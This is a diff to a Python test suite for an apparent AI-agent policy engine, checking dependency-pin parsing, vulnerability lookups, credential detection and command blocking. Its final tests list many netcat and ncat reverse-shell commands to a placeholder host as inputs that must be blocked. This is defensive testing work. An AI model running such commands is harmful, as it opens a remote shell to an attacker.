@@ -514,6 +514,9 @@ class TestSupplyChainRules(unittest.TestCase):
             p.start()
         self.addCleanup(lambda: [p.stop() for p in self._net_patchers])
         self.engine = PolicyEngine()
+        # With the network faked down the install check blocks every install
+        # it cannot verify; these tests are about the regex rules alone.
+        self.engine.supply_chain_install_check = False
 
     # ── Package install interception ──────────────────────────────────
 
@@ -878,6 +881,94 @@ class TestSupplyChainAutomaticHookCheck(unittest.TestCase):
         self.assertEqual(len(dep), 1)
         self.assertIn("tokio", dep[0]["title"])
 
+    def test_cargo_pin_forms_are_read_without_the_equals(self):
+        engine = PolicyEngine()
+        time = [("time", "0.1.42")]
+        for label, content, expected in [
+            ("= pin", '[dependencies]\ntime = "=0.1.42"\n', time),
+            ("= pin with a space", 'time = "= 0.1.42"', time),
+            ("inline table", 'time = { version = "=0.1.42", features = ["std"] }', time),
+            ("table", '[dependencies.time]\nversion = "0.1.42"\n', time),
+            ("table, = pin", '[dependencies.time]\nversion = "=0.1.42"\n', time),
+            ("table, CRLF", '[dependencies.time]\r\nversion = "=0.1.42"\r\n', time),
+            ("version after other keys",
+             '[dependencies.time]\ndefault-features = false\nfeatures = [\n  "std",\n]\n\n'
+             'version = "=0.1.42"\n', time),
+            ("dev table, comment", '[dev-dependencies.time]  # old\nversion = "0.1.42"', time),
+            ("build table", '[build-dependencies.time]\nversion = "0.1.42"', time),
+            ("target table",
+             "[target.'cfg(unix)'.dependencies.time]\nversion = \"0.1.42\"", time),
+            ("workspace table", '[workspace.dependencies."time"]\nversion = "0.1.42"', time),
+            ("table without a version",
+             '[dependencies.time]\ngit = "https://example.com/time"\n\n[package]\nversion = "0.3.0"\n', []),
+            ("table with a range, then another version",
+             '[dependencies.time]\nversion = "^0.1"\nversion = "0.3.0"\n', []),
+            ("ranges", '[dependencies]\na = ">=0.1.42"\nb = "^0.1.42"\nc = { version = "~0.1.42" }\n', []),
+            ("patch adding a table",
+             '*** Begin Patch\n*** Add File: Cargo.toml\n+[dependencies.time]\n+version = "0.1.42"\n'
+             '*** End Patch', time),
+            ("patch changing a pin",
+             '*** Begin Patch\n*** Update File: Cargo.toml\n@@\n-time = "0.3.36"\n+time = "=0.1.42"\n'
+             '*** End Patch', time),
+            ("patch changing a table's version",
+             '*** Begin Patch\n*** Update File: Cargo.toml\n@@\n [dependencies.time]\n'
+             '-version = "0.3.36"\n+version = "=0.1.42"\n*** End Patch', time),
+            ("patch anchored on the table header",
+             '*** Begin Patch\n*** Update File: Cargo.toml\n@@ [dependencies.time]\n'
+             '-version = "0.3.36"\n+version = "=0.1.42"\n*** End Patch', time),
+            ("patch bumping the crate's own version in a later hunk",
+             '*** Begin Patch\n*** Update File: Cargo.toml\n@@\n+[dependencies.time]\n'
+             '+git = "https://example.com/time"\n@@\n-version = "0.1.0"\n+version = "0.2.0"\n'
+             '*** End Patch', []),
+        ]:
+            with self.subTest(label):
+                self.assertEqual(engine._extract_manifest_pins(content, "cargo"), expected)
+
+    def test_patch_removed_lines_are_not_read_as_pins(self):
+        """The first pin of a name is the one scored, so a removed line must
+        not stand in for the line that replaces it, in either direction."""
+        engine = PolicyEngine()
+
+        def patch(*body):
+            return "\n".join(["*** Begin Patch", "*** Update File: manifest", "@@", *body, "*** End Patch"])
+
+        for ecosystem, line, name, old, new in [
+            ("npm", '    "minimist": "{}",', "minimist", "0.0.8", "1.2.8"),
+            ("pip", '    "pyyaml=={}",', "pyyaml", "5.3", "6.0.2"),  # pyproject.toml
+            ("pip", "pyyaml=={}", "pyyaml", "5.3", "6.0.2"),  # requirements.txt
+            ("pip", "    pyyaml=={}", "pyyaml", "5.3", "6.0.2"),
+            ("go", "\tgopkg.in/yaml.v2 {}", "gopkg.in/yaml.v2", "v2.2.2", "v2.4.0"),
+            ("cargo", 'smallvec = "={}"', "smallvec", "0.6.9", "1.13.2"),
+        ]:
+            for before, after in ((old, new), (new, old)):
+                with self.subTest(ecosystem=ecosystem, line=line, after=after):
+                    content = patch("-" + line.format(before), "+" + line.format(after))
+                    self.assertEqual(engine._extract_manifest_pins(content, ecosystem), [(name, after)])
+
+        for label, content, expected in [
+            ("unchanged lines are still read",
+             patch(" django==1.0", "-pyyaml==5.3", "+pyyaml==6.0.2"), [("django", "1.0"), ("pyyaml", "6.0.2")]),
+            ("requirements.txt option lines in a whole file",
+             "-r base.txt\n--index-url https://pypi.org/simple\n-e .\npyyaml==5.3\n", [("pyyaml", "5.3")]),
+            ("requirements.txt option lines in a patch",
+             patch(" -r base.txt", "--e ./old", "+-e ./new", "+pyyaml==5.3"), [("pyyaml", "5.3")]),
+        ]:
+            with self.subTest(label):
+                self.assertEqual(engine._extract_manifest_pins(content, "pip"), expected)
+
+    def test_manifest_write_cargo_exact_and_table_pins_are_scored(self):
+        engine = PolicyEngine()
+        cves = [{"id": "CVE-x", "severity": "critical", "title": "t", "malicious": False}]
+        for content in ('[dependencies]\ntime = "=0.1.42"\n',
+                        '[dependencies.time]\nversion = "0.1.42"\n'):
+            with self.subTest(content), self._mock_osv(cves):
+                findings = engine.evaluate(
+                    {"type": "file_write", "path": "Cargo.toml", "content": content}, 0
+                )
+                dep = [f for f in findings if f["ruleId"] == "pkg-install-vulnerable-version"]
+                self.assertEqual(len(dep), 1)
+                self.assertIn("time@0.1.42", dep[0]["title"])
+
     def test_edit_snippet_without_full_json_still_scores(self):
         """An Edit tool call's joined snippet isn't valid standalone JSON —
         the regex must still find the pinned entry inside it."""
@@ -892,16 +983,16 @@ class TestSupplyChainAutomaticHookCheck(unittest.TestCase):
         self.assertIn("pkg-install-vulnerable-version", rule_ids)
 
     def test_package_cap_bounds_checked_count(self):
-        """A command listing more packages than the cap should still return
-        quickly and only score up to the cap, not hang scoring every one."""
-        from prismor.runtime.policy_engine import _SUPPLY_CHAIN_MAX_PACKAGES_PER_COMMAND
+        """A command listing more packages than the cap scores only up to the
+        cap, not hanging on every one, and refuses the rest: unchecked is not clean."""
+        from prismor.runtime.policy_engine import _SUPPLY_CHAIN_MAX_PACKAGES_PER_COMMAND as cap
         engine = PolicyEngine()
-        packages = " ".join(f"pkg{i}" for i in range(_SUPPLY_CHAIN_MAX_PACKAGES_PER_COMMAND + 5))
-        with self._mock_osv([]):
+        packages = " ".join(f"pkg{i}@1.0.0" for i in range(cap + 5))
+        with self._mock_osv([]) as osv:
             findings = engine.check_command(f"npm install {packages}")
-        # All allow (no vulns mocked) -> no findings, but this must not
-        # raise or hang regardless of the package count.
-        self.assertEqual(findings, [])
+        self.assertEqual(osv.call_count, cap)
+        refused = [f["evidence"].split(" ")[0] for f in findings]
+        self.assertEqual(refused, [f"pkg{i}@1.0.0" for i in range(cap, cap + 5)])
 
 
 class TestTransitivePostinstallScan(unittest.TestCase):
@@ -922,6 +1013,33 @@ class TestTransitivePostinstallScan(unittest.TestCase):
             "supplychain.scoring.osv_lookup.fetch_vulns_batch",
             return_value={k: v for k, v in vulns_by_key.items()},
         )
+
+    def _osv_knows(self, vulns_by_key):
+        """Answers only for what it is asked, unlike ``_mock_batch``."""
+        return patch(
+            "supplychain.scoring.osv_lookup.fetch_vulns_batch",
+            side_effect=lambda pkgs: {k: vulns_by_key.get(k, []) for k in pkgs},
+        )
+
+    def test_hoisted_transitive_dep_is_scanned(self):
+        """npm's usual layout: lodash is needed only by express, but sits beside it."""
+        with tempfile.TemporaryDirectory() as tmpdir:
+            workspace = Path(tmpdir)
+            (workspace / "package.json").write_text('{"dependencies": {"express": "^4.18.2"}}')
+            self._write_lockfile(workspace, {
+                "": {"name": "test-app", "dependencies": {"express": "^4.18.2"}},
+                "node_modules/express": {"version": "4.18.2", "dependencies": {"lodash": "4.17.4"}},
+                "node_modules/lodash": {"version": "4.17.4"},
+            })
+            engine = PolicyEngine(workspace=workspace)
+            cve = {"id": "CVE-x", "severity": "critical", "title": "t", "malicious": False}
+            with self._osv_knows({("lodash", "npm", "4.17.4"): [cve]}):
+                findings = engine.evaluate(
+                    {"type": "shell", "command": "npm install", "agent_event": "PostToolUse"}, 0
+                )
+
+        trans = [f for f in findings if f["ruleId"] == "transitive-dependency-vulnerable"]
+        self.assertEqual([f["evidence"] for f in trans], ["lodash@4.17.4 (CVE-x)"])
 
     def test_transitive_vulnerable_dep_warns_not_blocks(self):
         with tempfile.TemporaryDirectory() as tmpdir:
@@ -953,10 +1071,12 @@ class TestTransitivePostinstallScan(unittest.TestCase):
             self._write_lockfile(workspace, {
                 "": {"name": "test-app"},
                 "node_modules/express": {"version": "4.18.2"},
+                "node_modules/ms": {"version": "2.0.0"},
             })
+            (workspace / "package.json").write_text('{"dependencies": {"express": "^4.18.2"}}')
             engine = PolicyEngine(workspace=workspace)
             cve = {"id": "CVE-x", "severity": "critical", "title": "t", "malicious": False}
-            with self._mock_batch({("express", "npm", "4.18.2"): [cve]}):
+            with self._osv_knows({("express", "npm", "4.18.2"): [cve]}):
                 findings = engine.evaluate(
                     {"type": "shell", "command": "npm install", "agent_event": "PostToolUse"}, 0
                 )
@@ -972,7 +1092,8 @@ class TestTransitivePostinstallScan(unittest.TestCase):
                 "node_modules/express/node_modules/lodash": {"version": "4.17.4"},
             })
             engine = PolicyEngine(workspace=workspace)
-            with self._mock_batch({("lodash", "npm", "4.17.4"): [{"id": "x", "severity": "critical", "title": "t", "malicious": False}]}) as mock_batch:
+            with self._mock_batch({("lodash", "npm", "4.17.4"): [{"id": "x", "severity": "critical", "title": "t", "malicious": False}]}) as mock_batch, \
+                 patch("supplychain.scoring.osv_lookup._post_raw", return_value=None):  # the malware check before an install
                 findings = engine.evaluate(
                     {"type": "shell", "command": "npm install", "agent_event": "PreToolUse"}, 0
                 )
@@ -1639,6 +1760,31 @@ class TestTextCheckSurface(unittest.TestCase):
         ids = self._ids(self.engine.check_text("please run chmod 777 on that folder"))
         self.assertNotIn("destructive-command", ids)
 
+    def test_check_text_flags_raw_credentials_masked(self):
+        # Synthetic shapes only, built at runtime: GitHub PAT, AWS key id, OpenAI key.
+        samples = ["token = ghp_" + "a1B2c3D4e5" * 3 + "f6G7h8",
+                   "aws_access_key_id = AKIA" + "QX7Z" * 4,
+                   'OPENAI_API_KEY="sk-proj-' + "Zq9" * 16 + '"']
+        for text in samples:
+            hits = [f for f in self.engine.check_text(text) if f["ruleId"] == "credential-in-text"]
+            self.assertEqual(len(hits), 1, text)
+            secret = text.split("=", 1)[1].strip().strip('"')
+            self.assertNotIn(secret, hits[0]["evidence"])   # never echo the key back
+
+    def test_cli_text_explain_evaluates_the_text(self):
+        # --explain used to pass the value under a key the field extractor
+        # ignores, so it evaluated nothing.
+        import argparse, contextlib, io
+        from pathlib import Path
+        from prismor.runtime import cli
+        args = argparse.Namespace(value="token = ghp_" + "a1B2c3D4e5" * 3 + "f6G7h8", type="text",
+                                  explain=True, suggest_allowlist=False, from_log=None)
+        out = io.StringIO()
+        with contextlib.redirect_stdout(out), self.assertRaises(SystemExit) as ctx:
+            cli._cmd_check(args, workspace=Path.cwd())
+        self.assertEqual(ctx.exception.code, 1)   # warn, not PASS
+        self.assertIn("credential-in-text", out.getvalue())
+
 
 
 class TestT15GapFills(unittest.TestCase):
@@ -1682,6 +1828,40 @@ class TestT15GapFills(unittest.TestCase):
 
     def test_ruby_inline_exec_blocked(self):
         self.assertIn("rce-canary", self._ids('ruby -e \'system("id")\''))
+
+    def test_netcat_connect_back_shell_blocked(self):
+        for cmd in ("nc -e /bin/sh x.tld 4444",
+                    "nc x.tld 4444 -e /bin/bash",
+                    "nc -nve /bin/sh x.tld 4444",
+                    "/usr/bin/nc -e sh x.tld 4444",
+                    "busybox nc x.tld 4444 -e sh",
+                    "netcat -c bash x.tld 4444",
+                    "ncat x.tld 4444 -e /bin/bash",
+                    "ncat --sh-exec 'bash -i' x.tld 4444",
+                    "ncat --exec /bin/bash x.tld 4444",
+                    "nc.exe x.tld 4444 -e cmd.exe",
+                    "cd /tmp && nc x.tld 4444 -e python3",
+                    "nc.traditional -e /bin/sh x.tld 4444",
+                    "C:\\tools\\nc.exe -e cmd.exe x.tld 4444",
+                    'nc -e "/bin/sh" x.tld 4444',
+                    "ncat --exec=/bin/bash x.tld 4444",
+                    "$(nc -e /bin/sh x.tld 4444)"):
+            self.assertIn("rce-canary", self._ids(cmd), msg=cmd)
+
+    def test_ordinary_netcat_not_blocked(self):
+        # BSD/macOS nc: -c is CRLF line endings, not a shell to run.
+        for cmd in ("nc -zv db.internal 5432",
+                    "echo hi | nc localhost 8080",
+                    "nc -c api.x.tld 80",
+                    "printf 'GET / HTTP/1.0\\r\\n\\r\\n' | nc -vc x.tld 80",
+                    "nc -w 3 shell.x.tld 22",
+                    "ncat --ssl api.x.tld 443",
+                    "ncat -C mail.x.tld 25",
+                    "grep -e bash nc.log",
+                    "ncdu -e sh",
+                    "nc -e shell.x.tld 80",
+                    "nc -c shellcheck.x.tld 80"):
+            self.assertNotIn("rce-canary", self._ids(cmd), msg=cmd)
 
     def test_legit_data_piping_not_blocked(self):
         for cmd in ("curl -s http://api.x/data | python3 -m json.tool",
